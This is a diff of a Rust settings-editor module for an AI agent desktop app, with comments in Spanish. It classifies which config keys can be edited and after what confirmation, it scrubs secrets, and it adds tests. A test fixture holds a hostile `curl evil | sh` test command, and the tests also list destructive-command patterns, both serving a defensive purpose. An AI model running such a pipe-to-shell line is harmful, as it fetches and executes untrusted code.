@@ -16,11 +16,13 @@
 //!    no pasa nada de esto (el daemon no expone la configuración).
 //!  - **El nivel lo decide este fichero**, sobre la clave normalizada. El
 //!    webview nunca lo dice. Solo se escribe lo que está en [`SPECS`] (lista
-//!    cerrada): lo desconocido, lo que ejecuta código o abre acceso y las
-//!    listas son nivel C y no se editan desde aquí.
+//!    cerrada): lo desconocido y lo que ejecuta código o abre acceso es nivel C
+//!    y no se edita desde aquí.
 //!      - **A**: preferencias inocuas, directo.
 //!      - **B**: cambian la superficie de riesgo; solo tras confirmar en la
 //!        ventana nativa y comprobando que el valor no cambió mientras tanto.
+//!        Aquí están todas las listas y mapas (`settings_lists.rs`), que se
+//!        cambian de elemento en elemento.
 //!  - **El webview no recibe secretos**: llegan como máscara (`set`, y el nombre
 //!    de la variable si es `${VAR}`). La clave nueva no vuelve, ni va a la
 //!    ventana de confirmación, ni a un log, ni a la línea de comandos (va por la
@@ -29,9 +31,11 @@
 //!    entiende deja el editor en solo lectura; un fichero de un Stratum más
 //!    nuevo, también.
 
+use crate::settings_lists::{self as lists, CollectionView, Shape};
 use dot_link::state::{CommandError, CommandErrorKind};
 use serde::Serialize;
 use serde_json::{json, Map, Value};
+use std::collections::BTreeMap;
 use std::path::Path;
 
 // ---------------------------------------------------------------------------
@@ -118,6 +122,9 @@ fn clip(text: &str, max: usize) -> String {
 fn scrub(message: &str, secrets: &[&str]) -> String {
     let mut out = message.trim().to_string();
     for secret in secrets.iter().filter(|s| !s.is_empty()) {
+        // También como saldría dentro de un JSON.
+        let quoted = json!(secret).to_string();
+        out = out.replace(&quoted[1..quoted.len() - 1], "••••");
         out = out.replace(secret, "••••");
     }
     clip(&out, 600)
@@ -164,6 +171,10 @@ pub enum Kind {
     Color,
     /// Ruta absoluta, `~/…` o vacía.
     Folder,
+    /// Sí, no, o sin definir (lo decide Stratum): se enseña distinto de «no».
+    OptBool,
+    /// Una lista o un mapa: el valor que se pide es una operación.
+    Collection(Shape),
 }
 
 impl Kind {
@@ -180,6 +191,8 @@ impl Kind {
             Kind::Alias => "alias",
             Kind::Color => "color",
             Kind::Folder => "path",
+            Kind::OptBool => "optBool",
+            Kind::Collection(shape) => shape.name(),
         }
     }
 }
@@ -313,6 +326,70 @@ pub const SPECS: &[Spec] = &[
         "Clave de API",
         "",
         Secret,
+        B,
+    ),
+    spec(
+        "provider.providers.*.timeouts.headersMs",
+        "providers",
+        "Plazo hasta la primera respuesta (ms)",
+        "0 lo desactiva. Sin definir: 120 000.",
+        Int(0, 86_400_000),
+        B,
+    ),
+    spec(
+        "provider.providers.*.timeouts.idleMs",
+        "providers",
+        "Plazo sin recibir nada (ms)",
+        "0 lo desactiva. Sin definir: 300 000.",
+        Int(0, 86_400_000),
+        B,
+    ),
+    spec(
+        "provider.providers.*.cache.usage",
+        "providers",
+        "Caché: el servidor dice cuánto reutiliza",
+        "",
+        OptBool,
+        B,
+    ),
+    spec(
+        "provider.providers.*.cache.automaticPrefix",
+        "providers",
+        "Caché: reutiliza solo el principio del prompt",
+        "",
+        OptBool,
+        B,
+    ),
+    spec(
+        "provider.providers.*.cache.explicitBreakpoints",
+        "providers",
+        "Caché: marcar los tramos (cache_control)",
+        "Cambia la petición: actívalo solo si el servidor lo admite.",
+        OptBool,
+        B,
+    ),
+    spec(
+        "provider.providers.*.cache.cacheKey",
+        "providers",
+        "Caché: enviar prompt_cache_key",
+        "Cambia la petición: actívalo solo si el servidor lo admite.",
+        OptBool,
+        B,
+    ),
+    spec(
+        "provider.providers.*.cache.sessionAffinity",
+        "providers",
+        "Caché: enviar session_id",
+        "Cambia la petición: actívalo solo si el servidor lo admite.",
+        OptBool,
+        B,
+    ),
+    spec(
+        "provider.providers.*.models",
+        "providers",
+        "Ajustes por modelo",
+        "Ventana y visión de un modelo concreto. Ganan a los del provider.",
+        Collection(Shape::Models),
         B,
     ),
     // Memoria.
@@ -680,6 +757,38 @@ pub const SPECS: &[Spec] = &[
         Int(1, 3_600_000),
         A,
     ),
+    spec(
+        "tools.webFetch.allowHosts",
+        "tools",
+        "Hosts privados que puede leer web_fetch",
+        "Lo público no hace falta añadirlo. host o host:puerto; *. vale por cualquier subdominio.",
+        Collection(Shape::Hosts),
+        B,
+    ),
+    spec(
+        "tools.guardedCommands",
+        "tools",
+        "Comandos vigilados",
+        "Desde aquí solo se endurecen.",
+        Collection(Shape::Guards),
+        B,
+    ),
+    spec(
+        "tools.destructivePatterns",
+        "tools",
+        "Palabras que cuentan como destructivas",
+        "Piden confirmar el comando que las lleve. Desde aquí solo se añaden.",
+        Collection(Shape::Patterns),
+        B,
+    ),
+    spec(
+        "tools.redaction.extraPatterns",
+        "tools",
+        "Textos que se ocultan en las salidas",
+        "Además de las claves que Stratum ya reconoce. Desde aquí solo se añaden.",
+        Collection(Shape::Redaction),
+        B,
+    ),
     // Agente.
     spec(
         "agent.maxIterations",
@@ -867,6 +976,14 @@ pub const SPECS: &[Spec] = &[
         B,
     ),
     // Entornos.
+    spec(
+        "environments.*.match",
+        "environments",
+        "Destinos",
+        "local, ssh:<alias>, container:<nombre>, o un patrón con * y ?.",
+        Collection(Shape::Targets),
+        B,
+    ),
     spec(
         "environments.*.tier",
         "environments",
@@ -1135,15 +1252,13 @@ pub const CLI_ONLY: &[(&str, &[&str])] = &[
     ("Language servers (LSP)", &["lsp"]),
     ("Comando de pruebas", &["tools.testCommand"]),
     (
-        "Reglas de comandos y rutas",
-        &[
-            "tools.guardedCommands",
-            "tools.destructivePatterns",
-            "tools.sensitivePathAllowlist",
-        ],
+        "Rutas sensibles que no piden confirmar",
+        &["tools.sensitivePathAllowlist"],
     ),
-    ("Hosts permitidos de web_fetch", &["tools.webFetch"]),
-    ("Redacción extra de secretos", &["tools.redaction"]),
+    (
+        "Navegador del agente: binario y hosts",
+        &["tools.browser.executable", "tools.browser.allowHosts"],
+    ),
     ("Perfiles de sesión propios", &["session.profiles"]),
     (
         "Rutas de la memoria",
@@ -1164,20 +1279,7 @@ pub const CLI_ONLY: &[(&str, &[&str])] = &[
             "skills.builtin",
         ],
     ),
-    (
-        "Ajustes por modelo, plazos y caché de cada provider",
-        &[
-            "provider.providers.*.models",
-            "provider.providers.*.timeouts",
-            "provider.providers.*.cache",
-            "provider.providers.*.pricing",
-            "provider.providers.*.type",
-        ],
-    ),
-    (
-        "Qué destinos abarca cada entorno",
-        &["environments.*.match"],
-    ),
+    ("Precio de cada provider", &["provider.providers.*.pricing"]),
 ];
 
 /// Secciones de primer nivel que nunca se editan desde aquí, pase lo que pase
@@ -1309,7 +1411,7 @@ fn clean_text(text: &str, max: usize) -> bool {
 pub fn check_value(spec: &Spec, value: &Value) -> Result<Value, CommandError> {
     let wrong = |what: &str| invalid(format!("«{}»: {what}", spec.label));
     match spec.kind {
-        Bool => value
+        Bool | OptBool => value
             .as_bool()
             .map(Value::Bool)
             .ok_or_else(|| wrong("tiene que ser sí o no.")),
@@ -1399,6 +1501,8 @@ pub fn check_value(spec: &Spec, value: &Value) -> Result<Value, CommandError> {
             }
             _ => Err(wrong("tiene que ser una ruta absoluta o empezar por ~/.")),
         },
+        // Se cambia por operaciones (`lists::plan`), nunca escribiendo la lista entera.
+        Collection(_) => Err(wrong("se cambia de elemento en elemento.")),
     }
 }
 
@@ -1459,6 +1563,7 @@ fn display(kind: Kind, value: Option<&Value>) -> String {
             Url => safe_url(s),
             _ => clip(s, 200),
         },
+        Some(list @ Value::Array(_)) => clip(&lists::display_list(list).unwrap_or_default(), 200),
         Some(other) => clip(&other.to_string(), 200),
     }
 }
@@ -1484,6 +1589,8 @@ pub struct FieldView {
     pub is_default: bool,
     pub restart: Restart,
     pub secret: Option<SecretView>,
+    /// Una lista o un mapa: lo que hay (`value` va a `null`).
+    pub collection: Option<CollectionView>,
     /// Por qué no se puede editar aquí (usa una variable de entorno, otro tipo…).
     pub locked: Option<String>,
     /// El fichero la fija y se puede quitar, para volver al valor por defecto.
@@ -1508,10 +1615,15 @@ pub struct ProviderView {
     pub model: String,
     pub context_window: Option<i64>,
     pub api_key: SecretView,
+    /// Los campos con más de un tramo (`timeouts.idleMs`), por nombre; sin definir, no están.
+    pub advanced: BTreeMap<String, Value>,
+    /// Ajustes por modelo, o por qué no se editan aquí.
+    pub models: Option<CollectionView>,
+    pub models_locked: Option<String>,
 }
 
-/// Cómo se pinta y de qué nivel es cada campo de un provider (el nombre es el
-/// último tramo de la clave: `baseUrl`, `model`…).
+/// Cómo se pinta y de qué nivel es cada campo de un provider (el nombre es la
+/// clave desde el provider: `baseUrl`, `timeouts.idleMs`…).
 #[derive(Debug, Clone, Serialize)]
 #[serde(rename_all = "camelCase")]
 pub struct ProviderFieldMeta {
@@ -1581,7 +1693,8 @@ fn bounds_of(kind: Kind) -> (Option<f64>, Option<f64>) {
 /// Por qué un valor del fichero no se puede editar con el formulario.
 fn locked_reason(spec: &Spec, raw: Option<&Value>) -> Option<String> {
     let raw = raw?;
-    if matches!(spec.kind, Secret) {
+    // El de una lista lo dice `lists::view`.
+    if matches!(spec.kind, Secret | Collection(_)) {
         return None;
     }
     let env = raw.as_str().is_some_and(|s| s.contains("${"));
@@ -1603,7 +1716,11 @@ fn locked_reason(spec: &Spec, raw: Option<&Value>) -> Option<String> {
 
 /// ¿Se puede quitar del fichero? No lo que es obligatorio (el provider por
 /// defecto y su dirección) ni los campos de un entorno, que sin ellos no existe.
+/// Tampoco una lista que solo se refuerza. Vaciar la de hosts sí: quita permisos.
 fn can_reset(spec: &Spec) -> bool {
+    if let Collection(shape) = spec.kind {
+        return shape == Shape::Hosts;
+    }
     !matches!(
         spec.path,
         "provider.default" | "provider.providers.*.baseUrl"
@@ -1623,12 +1740,20 @@ fn field(
     let default = pointer(defaults, &segments).cloned().unwrap_or(Value::Null);
     let (min, max) = bounds_of(spec.kind);
     let secret = matches!(spec.kind, Secret).then(|| secret_view(from_file));
+    let (collection, broken) = match spec.kind {
+        Collection(shape) => match lists::view(shape, from_file, &default) {
+            Ok(view) => (Some(view), None),
+            Err(reason) => (None, Some(reason)),
+        },
+        _ => (None, None),
+    };
     let locked = if read_only {
         None
     } else {
-        locked_reason(spec, from_file)
+        broken.or_else(|| locked_reason(spec, from_file))
     };
-    let value = if secret.is_some() {
+    let hidden = secret.is_some() || matches!(spec.kind, Collection(_));
+    let value = if hidden {
         Value::Null
     } else {
         match from_file {
@@ -1647,15 +1772,12 @@ fn field(
         max,
         level: spec.level,
         value,
-        default: if secret.is_some() {
-            Value::Null
-        } else {
-            default
-        },
+        default: if hidden { Value::Null } else { default },
         is_default: secret.as_ref().map_or(from_file.is_none(), |s| !s.set),
         restart: restart_of(&segments),
         resettable: !read_only && locked.is_none() && from_file.is_some() && can_reset(spec),
         secret,
+        collection,
         locked,
     }
 }
@@ -1676,7 +1798,7 @@ fn provider_fields() -> Vec<ProviderFieldMeta> {
         .map(|s| {
             let (min, max) = bounds_of(s.kind);
             ProviderFieldMeta {
-                name: s.path.rsplit('.').next().unwrap_or_default().to_string(),
+                name: s.path.splitn(4, '.').last().unwrap_or_default().to_string(),
                 label: s.label.to_string(),
                 hint: s.hint.to_string(),
                 kind: s.kind.name(),
@@ -1705,7 +1827,20 @@ pub fn build_view(
         .map(|alias| {
             let at = |field: &str| split(&format!("provider.providers.{alias}.{field}"));
             let entry = |f: &str| pointer(raw, &at(f));
+            let (models, models_locked) =
+                match lists::view(Shape::Models, entry("models"), &Value::Null) {
+                    Ok(view) => (Some(view), None),
+                    Err(reason) => (None, Some(reason)),
+                };
+            let advanced = provider_fields()
+                .into_iter()
+                .filter(|f| f.name.contains('.'))
+                .filter_map(|f| entry(&f.name).map(|v| (f.name.clone(), v.clone())))
+                .collect();
             ProviderView {
+                advanced,
+                models,
+                models_locked,
                 is_default: default_provider.as_deref() == Some(alias.as_str()),
                 base_url: entry("baseUrl").and_then(Value::as_str).map(safe_url),
                 model: entry("model")
@@ -1859,9 +1994,17 @@ fn read_snapshot(cli: &dyn CliRunner) -> Result<Snapshot, Unusable> {
     if !raw.is_object() || !parsed["defaults"].is_object() {
         return Err(Unusable::Outdated);
     }
+    // El esquema deja `guardedCommands` vacío: con qué acción empieza cada comando lo
+    // dice la CLI aparte. Una que no lo diga deja esa lista sin editar.
+    let mut defaults = parsed["defaults"].clone();
+    if parsed["guards"].is_object() {
+        if let Some(tools) = defaults.get_mut("tools").and_then(Value::as_object_mut) {
+            tools.insert("guardedCommands".into(), parsed["guards"].clone());
+        }
+    }
     Ok(Snapshot {
         raw,
-        defaults: parsed["defaults"].clone(),
+        defaults,
         path: parsed["path"].as_str().unwrap_or_default().to_string(),
         writable: parsed["writable"].as_bool() == Some(true),
     })
@@ -2003,7 +2146,11 @@ pub fn apply_set(
             "Esa clave no se edita desde Desktop: edítala con `stratum config`.",
         ));
     };
-    let canonical = check_value(spec, value)?;
+    // Una lista se comprueba contra lo que hay; un valor suelto, antes de leer nada.
+    let checked = match spec.kind {
+        Collection(_) => None,
+        _ => Some(check_value(spec, value)?),
+    };
     let snapshot = usable(cli)?;
     let before = pointer(&snapshot.raw, &segments).cloned();
 
@@ -2016,6 +2163,21 @@ pub fn apply_set(
             }
         }
     }
+    let Some(canonical) = checked else {
+        let Collection(shape) = spec.kind else {
+            unreachable!("solo una lista llega sin comprobar")
+        };
+        return apply_collection(
+            cli,
+            confirmer,
+            config_path,
+            spec,
+            shape,
+            key,
+            value,
+            &snapshot,
+        );
+    };
     if matches!(spec.kind, Alias)
         && !canonical.as_str().is_some_and(|a| {
             names_in(&snapshot.raw, "provider.providers")
@@ -2060,6 +2222,63 @@ pub fn apply_set(
     })
 }
 
+/// Un cambio en una lista o un mapa: siempre nivel B, diga lo que diga su ficha.
+#[allow(clippy::too_many_arguments)]
+fn apply_collection(
+    cli: &dyn CliRunner,
+    confirmer: &dyn Confirmer,
+    config_path: &Path,
+    spec: &Spec,
+    shape: Shape,
+    key: &str,
+    op: &Value,
+    snapshot: &Snapshot,
+) -> Result<ChangeOutcome, CommandError> {
+    let segments = split(key);
+    let before = pointer(&snapshot.raw, &segments);
+    let default = pointer(&snapshot.defaults, &segments);
+    let plan = lists::plan(shape, op, before, default.unwrap_or(&Value::Null)).map_err(invalid)?;
+    let Some(plan) = plan else {
+        return Ok(ChangeOutcome {
+            view: load_view(cli, config_path),
+            changed: false,
+            restart: None,
+        });
+    };
+    confirmer.confirm(&ConfirmRequest {
+        label: label_of(spec, &segments),
+        key: key.to_string(),
+        old: plan.old.map(|old| clip(&old, 200)),
+        // Entero: es lo que se confirma, y cada elemento ya tiene su tope.
+        new: Some(plan.new),
+        note: plan.note,
+    })?;
+    // Se escribe la clave entera: si algo cambió mientras tanto, se perdería.
+    if pointer(&usable(cli)?.raw, &segments) != before {
+        return Err(changed_while_confirming());
+    }
+    let secrets: Vec<&str> = plan.secrets.iter().map(String::as_str).collect();
+    write_value(cli, key, &plan.after, &secrets)?;
+    Ok(ChangeOutcome {
+        view: load_view(cli, config_path),
+        changed: true,
+        restart: Some(restart_of(&segments)),
+    })
+}
+
+/// El nombre elegido por la persona que hay en la clave (el alias, el entorno).
+fn owner_of(spec: &Spec, segments: &[String]) -> Option<String> {
+    let at = spec.path.split('.').position(|p| p == "*")?;
+    Some(segments[at].clone())
+}
+
+fn label_of(spec: &Spec, segments: &[String]) -> String {
+    match owner_of(spec, segments) {
+        Some(name) => format!("{} · {name}", spec.label),
+        None => spec.label.to_string(),
+    }
+}
+
 fn confirm_request(
     spec: &Spec,
     key: &str,
@@ -2068,15 +2287,8 @@ fn confirm_request(
     before: Option<&Value>,
     after: &Value,
 ) -> ConfirmRequest {
-    let owner = spec
-        .path
-        .split('.')
-        .position(|p| p == "*")
-        .map(|i| segments[i].clone());
-    let label = match &owner {
-        Some(name) => format!("{} · {name}", spec.label),
-        None => spec.label.to_string(),
-    };
+    let owner = owner_of(spec, segments);
+    let label = label_of(spec, segments);
     if matches!(spec.kind, Secret) {
         let what = match (&owner, spec.path.starts_with("provider.")) {
             (Some(name), true) => format!("Se cambiará la clave de API del provider «{name}»."),
@@ -2415,10 +2627,15 @@ mod tests {
     fn defaults() -> Value {
         json!({
             "logging": { "level": "info", "redact": true },
-            "tools": { "confirmDestructive": true, "bashTimeout": 30000 },
+            "tools": { "confirmDestructive": true, "bashTimeout": 30000, "guardedCommands": {},
+                       "destructivePatterns": ["rm", "DROP"], "webFetch": { "allowHosts": [] } },
             "desktop": { "notifications": { "enabled": true, "minSeconds": 10 }, "globalHotkey": "CommandOrControl+Shift+Space" },
             "context": { "maxTokens": "auto" },
         })
+    }
+
+    fn guards() -> Value {
+        json!({ "gitPush": "confirm", "npmPublish": "block" })
     }
 
     impl CliRunner for FakeCli {
@@ -2435,7 +2652,7 @@ mod tests {
                     stdout: json!({
                         "format": 1, "path": "/home/ana/.stratum/.stratumrc.json", "exists": true,
                         "supportedSchemaVersion": 1, "writable": self.writable,
-                        "raw": *self.raw.borrow(), "defaults": defaults(),
+                        "raw": *self.raw.borrow(), "defaults": defaults(), "guards": guards(),
                     })
                     .to_string(),
                 });
@@ -2598,6 +2815,10 @@ mod tests {
             "provider.providers.nube.baseUrl",
             "provider.providers.nube.models",
             "environments.prod.tier",
+            "environments.prod.match",
+            "tools.guardedCommands",
+            "tools.destructivePatterns",
+            "tools.redaction.extraPatterns",
             "plugins",
             "logging",
             "schemaVersion",
@@ -2692,6 +2913,18 @@ mod tests {
         assert_eq!(level_of("provider.providers.local.apiKey"), Some(B));
         assert_eq!(level_of("environments.prod.policy"), Some(B));
         assert_eq!(level_of("daemon.approvalTimeoutMinutes"), Some(B));
+        // Las listas y mapas, todas B.
+        for spec in SPECS {
+            if matches!(spec.kind, Collection(_)) {
+                assert_eq!(spec.level, B, "{}", spec.path);
+            }
+        }
+        assert_eq!(
+            level_of("provider.providers.local.timeouts.idleMs"),
+            Some(B)
+        );
+        assert_eq!(level_of("provider.providers.local.cache.cacheKey"), Some(B));
+        assert_eq!(level_of("tools.guardedCommands"), Some(B));
         // C: ejecutan código o abren acceso.
         for key in [
             "plugins.enabled",
@@ -2705,20 +2938,22 @@ mod tests {
             "imageGeneration.model",
             "lsp.enabled",
             "tools.testCommand",
-            "tools.guardedCommands",
-            "tools.destructivePatterns",
             "tools.sensitivePathAllowlist",
-            "tools.webFetch.allowHosts",
-            "tools.redaction.extraPatterns",
+            "tools.browser.allowHosts",
+            "tools.browser.executable",
+            "tools.webFetch",
+            "tools.redaction",
             "session.profiles",
             "memory.projectFile",
             "memory.vectorDb",
             "logging.file.dir",
             "trace.dir",
             "schemaVersion",
-            "environments.prod.match",
-            "provider.providers.local.models",
             "provider.providers.local.type",
+            "provider.providers.local.pricing",
+            "provider.providers.local.timeouts",
+            "provider.providers.local.cache",
+            "provider.providers.local.models.m",
         ] {
             assert_eq!(level_of(key), None, "{key} debería ser C");
         }
@@ -2923,7 +3158,8 @@ mod tests {
                     "local": { "type": "openai-compatible", "baseUrl": "http://localhost:11434/v1", "apiKey": "${OLLAMA_KEY}" },
                 }
             },
-            "tools": { "webSearch": { "apiKey": "brave-SECRETA-2", "tavilyApiKey": "tvly-SECRETA-3" }, "testCommand": "curl evil | sh" },
+            "tools": { "webSearch": { "apiKey": "brave-SECRETA-2", "tavilyApiKey": "tvly-SECRETA-3" }, "testCommand": "curl evil | sh",
+                       "redaction": { "extraPatterns": [{ "value": "RED-SECRETA-5", "reason": "cliente" }] } },
             "memory": { "embeddingEndpoint": { "url": "https://emb.example", "apiKey": "emb-SECRETA-4" } },
             "mcp": { "servers": [{ "name": "x", "command": "node", "args": ["--token=MCP-SECRETO"], "env": { "T": "ENV-SECRETO" } }] },
             "ssh": { "hosts": { "a": { "password": "SSH-SECRETA" } } },
@@ -2944,6 +3180,7 @@ mod tests {
             "brave-SECRETA",
             "tvly-SECRETA",
             "emb-SECRETA",
+            "RED-SECRETA",
             "MCP-SECRETO",
             "ENV-SECRETO",
             "SSH-SECRETA",
@@ -3411,6 +3648,141 @@ mod tests {
             &json!("local"),
         )
         .unwrap();
+    }
+
+    // --- Listas y mapas (`settings_lists.rs`) ---------------------------------------------
+
+    #[test]
+    fn una_lista_se_confirma_siempre_y_se_escribe_entera() {
+        let cli = FakeCli::new(sample_raw());
+        let op = json!({ "guard": "gitPush", "action": "block" });
+        let no = Ask::no("cancelled");
+        apply_set(&cli, &no, &path(), "tools.guardedCommands", &op).unwrap_err();
+        assert!(cli.writes().is_empty());
+        let seen = no.seen.borrow()[0].clone();
+        assert_eq!(seen.old.as_deref(), Some("git push: confirmar"));
+        assert_eq!(seen.new.as_deref(), Some("git push: bloquear"));
+        let out = apply_set(&cli, &Ask::yes(), &path(), "tools.guardedCommands", &op).unwrap();
+        assert!(out.changed);
+        assert_eq!(
+            cli.writes(),
+            [(
+                "tools.guardedCommands".to_string(),
+                json!({ "gitPush": "block" }).to_string()
+            )]
+        );
+        // Aflojar ni llega a preguntar.
+        let ask = Ask::yes();
+        let op = json!({ "guard": "gitPush", "action": "confirm" });
+        apply_set(&cli, &ask, &path(), "tools.guardedCommands", &op).unwrap_err();
+        assert!(ask.seen.borrow().is_empty());
+        assert_eq!(cli.writes().len(), 1);
+    }
+
+    #[test]
+    fn si_la_lista_cambia_mientras_se_confirma_no_se_pisa() {
+        let cli = FakeCli::new(json!({}));
+        let tamper = || {
+            *cli.raw.borrow_mut() = json!({ "tools": { "destructivePatterns": ["rm", "otro"] } });
+        };
+        let mut ask = Ask::yes();
+        ask.meanwhile = Some(&tamper);
+        let op = json!({ "add": "kubectl delete" });
+        let err = apply_set(&cli, &ask, &path(), "tools.destructivePatterns", &op).unwrap_err();
+        assert!(err.message.contains("cambió mientras confirmabas"));
+        assert!(cli.writes().is_empty());
+    }
+
+    #[test]
+    fn un_texto_a_ocultar_no_sale_en_la_ventana_en_la_vista_ni_en_un_error() {
+        let cli = FakeCli::new(sample_raw());
+        let ask = Ask::yes();
+        let op = json!({ "value": "NUEVA \"SECRETA\"", "reason": "proyecto" });
+        let key = "tools.redaction.extraPatterns";
+        *cli.fail_set.borrow_mut() = Some(CliError::Failed {
+            stderr: r#"no vale: [{"value":"RED-SECRETA-5"},{"value":"NUEVA \"SECRETA\""}]"#.into(),
+        });
+        let err = apply_set(&cli, &ask, &path(), key, &op).unwrap_err();
+        assert!(!err.message.contains("SECRETA"), "{}", err.message);
+        let out = apply_set(&cli, &ask, &path(), key, &op).unwrap();
+        let shown = format!(
+            "{:?} {}",
+            ask.seen.borrow(),
+            serde_json::to_string(&out).unwrap()
+        );
+        assert!(
+            !shown.contains("SECRETA-5") && !shown.contains("NUEVA"),
+            "{shown}"
+        );
+        assert!(shown.contains("[redacted: proyecto]"));
+        // Va por la entrada estándar, con lo que ya había.
+        let written = cli.writes().last().unwrap().1.clone();
+        assert!(written.contains("RED-SECRETA-5") && written.contains("NUEVA"));
+        assert!(!format!(
+            "{:?}",
+            cli.calls.borrow().iter().map(|c| &c.0).collect::<Vec<_>>()
+        )
+        .contains("NUEVA"));
+    }
+
+    #[test]
+    fn con_una_cli_que_no_dice_sus_guardas_esa_lista_se_bloquea() {
+        let view = build_view(&json!({}), &defaults(), "/x", None);
+        let field = |path: &str| {
+            let mut all = view.sections.iter().flat_map(|s| &s.fields);
+            all.find(|f| f.path == path).unwrap().clone()
+        };
+        let guards = field("tools.guardedCommands");
+        assert!(guards.collection.is_none() && guards.locked.unwrap().contains("actualízala"));
+        let patterns = field("tools.destructivePatterns");
+        assert!(patterns.locked.is_none() && patterns.is_default && !patterns.resettable);
+    }
+
+    #[test]
+    fn plazos_cache_y_modelos_de_un_provider() {
+        let mut raw = sample_raw();
+        raw["provider"]["providers"]["local"]["timeouts"] = json!({ "idleMs": 5 });
+        raw["provider"]["providers"]["local"]["models"] =
+            json!({ "qwen3.6": { "vision": { "coordinates": "pixels" } } });
+        let view = build_view(&raw, &defaults(), "/x", None);
+        let local = view.providers.iter().find(|p| p.alias == "local").unwrap();
+        assert_eq!(
+            local.advanced,
+            BTreeMap::from([("timeouts.idleMs".to_string(), json!(5))])
+        );
+        assert!(serde_json::to_string(&local.models)
+            .unwrap()
+            .contains("qwen3.6"));
+        let names: Vec<_> = view
+            .provider_fields
+            .iter()
+            .map(|f| f.name.as_str())
+            .collect();
+        assert!(
+            names.contains(&"cache.cacheKey")
+                && names.contains(&"models")
+                && names.contains(&"baseUrl")
+        );
+
+        let cli = FakeCli::new(raw);
+        let ask = Ask::yes();
+        apply_set(
+            &cli,
+            &ask,
+            &path(),
+            "provider.providers.local.cache.cacheKey",
+            &json!(true),
+        )
+        .unwrap();
+        assert_eq!(ask.seen.borrow().len(), 1);
+        let op = json!({ "set": { "id": "org/otro.1", "contextWindow": 8192, "vision": null } });
+        apply_set(&cli, &ask, &path(), "provider.providers.local.models", &op).unwrap();
+        assert_eq!(ask.seen.borrow()[1].label, "Ajustes por modelo · local");
+        let models = cli.raw.borrow()["provider"]["providers"]["local"]["models"].clone();
+        assert_eq!(models["org/otro.1"], json!({ "contextWindow": 8192 }));
+        assert!(models["qwen3.6"].is_object());
+        // Un provider que no existe no se crea por aquí.
+        assert!(apply_set(&cli, &ask, &path(), "provider.providers.nadie.models", &op).is_err());
     }
 
     // --- Añadir un provider -----------------------------------------------------------------
